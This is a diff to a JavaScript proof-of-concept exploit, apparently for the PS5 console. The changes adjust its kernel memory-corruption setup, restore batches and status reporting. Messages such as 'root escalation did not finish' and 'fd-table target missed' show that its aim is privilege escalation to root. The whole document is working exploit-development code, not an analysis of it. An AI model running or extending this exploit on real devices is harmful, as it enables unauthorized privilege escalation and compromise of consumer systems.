@@ -1280,7 +1280,7 @@ function poc_run() {
     } else if (q.phase === 'restore_targets') {
       const tgts = q.targets || [];
       q.restoreBatchStart = q.restoreIdx;
-      const n = Math.min(16, Math.max(0, tgts.length - q.restoreIdx));
+      const n = Math.min(globalThis.KRAKEN_GALBERIK_COMPAT ? 1 : 16, Math.max(0, tgts.length - q.restoreIdx));
       q.restoreBatchN = n;
       for (let k = 0; k < n; k++) {
         const tgt = tgts[q.restoreIdx + k];
@@ -1638,7 +1638,7 @@ function p756SetupExploit(q, c1, c2, tailChunks, expectedDups) {
     const scan = pair[0], region = pair[1];
     // The active cap16k table can live on either donor, independent of which
     // donor supplied the retired-tail KVA pointer.
-    for (const bp of scan.cap16k) {
+    for (const bp of (globalThis.KRAKEN_GALBERIK_COMPAT ? [] : scan.cap16k)) {
       const sb = 8 + 14 * 0x30;
       const off = bp * P756_SZ + sb;
       const fp0 = p756U64(scan.b, off);
@@ -1693,8 +1693,13 @@ function p756EmitFinal(q, err) {
   const okAll = !!(q.exploitReady && q.verifyOk && q.dbgRootFinal && q.jxOk);
   globalThis.PS5_PROBE_SUCCESS = okAll;
   globalThis.PS5_PROBE_KIND = 'P756';
+  globalThis.PS5_PROBE_GC_STUCK = !!(q.gcStuck && !okAll);
   if (okAll) globalThis.PS5_PROBE_MESSAGE = '';
-  else if (!q.exploitReady) globalThis.PS5_PROBE_MESSAGE = (q.stop && q.lastDup < 0) ? 'probe setup failed (early stage / GPU submit)' : ((q.tails && q.tails.length) ? 'tail candidate invalid' : 'tail page missed');
+  else if (!q.exploitReady) {
+    if (q.gcStuck) globalThis.PS5_PROBE_MESSAGE = 'GC/GPU submit stuck (EAGAIN) — fully power off the PS5';
+    else if (q.stop && q.lastDup < 0) globalThis.PS5_PROBE_MESSAGE = 'probe setup failed (early stage / GPU submit)';
+    else globalThis.PS5_PROBE_MESSAGE = ((q.tails && q.tails.length) ? 'tail candidate invalid' : 'tail page missed');
+  }
   else if (q.hitFd < 0) globalThis.PS5_PROBE_MESSAGE = 'tail hit but fd-table target missed';
   else if (!q.verifyOk) globalThis.PS5_PROBE_MESSAGE = 'verified fd but write check failed';
   else if (!q.dbgRootFinal) globalThis.PS5_PROBE_MESSAGE = 'root escalation did not finish';
@@ -1775,6 +1780,7 @@ function poc_done() {
     const basePatQwords = P756_PAGES * (P756_SZ / 8);
     try { const c = p756Scan(P756_DST, P756_PAGES); patN = c.pat; ctl = (c.pat === basePatQwords) ? 1 : 0; } catch (e) {}
     const err = p756ReadErrno(v, q);
+    q.gcStuck = (sub < 0 && patN === 0);
     p756Sync('P756B', `mmP=0x${(mmP >>> 0).toString(16)}|mmD=0x${(mmD >>> 0).toString(16)}|mmC=0x${(mmC >>> 0).toString(16)}|mmS=0x${(mmS >>> 0).toString(16)}|zero=${zD},${zC},${zS}|ml=${ml}|wAll=${wAll}|wc=${wc}|rc=${rc}|sub=${sub}|slp=${sl}|pat=${patN}|ctl=${ctl}|firstDup=${q.firstDup}|err=${err}`);
     // Smart-close path: emit final console verdict once firstDup is known.
     if (SC && !q.consoleDetected) {
@@ -2351,9 +2357,19 @@ function poc_done() {
         }
         q.restoreAllOk = q.restoreAllOk && batchOk;
         q.restoreLast = last;
+        const __batchN = q.restoreBatchN;
         q.restoreIdx += q.restoreBatchN;
         q.restoreDid = false;
         q.restoreBatchN = 0;
+        if (globalThis.KRAKEN_GALBERIK_COMPAT) {
+          let detail = '';
+          for (let k2 = 0; k2 < __batchN; k2++) {
+            const pfx2 = 'rs' + k2;
+            const rr = [rv(pfx2 + 'Seek'), rv(pfx2 + 'W'), rv(pfx2 + 'Seek2'), rv(pfx2 + 'R'), rv(pfx2 + 'CmdW'), rv(pfx2 + 'CmdR'), rv(pfx2 + 'Submit'), rv(pfx2 + 'Sleep')];
+            detail += `|d${k2}=${rr.join(',')}`;
+          }
+          p756Sync('P756RS', `restored=${q.restoreIdx}/${(q.targets || []).length}|batchOk=${batchOk ? 1 : 0}|allOk=${q.restoreAllOk ? 1 : 0}|last=${last.join(',')}${detail}|err=${err}`);
+        }
       }
       const total = (q.targets || []).length;
       if (q.restoreIdx >= total) {
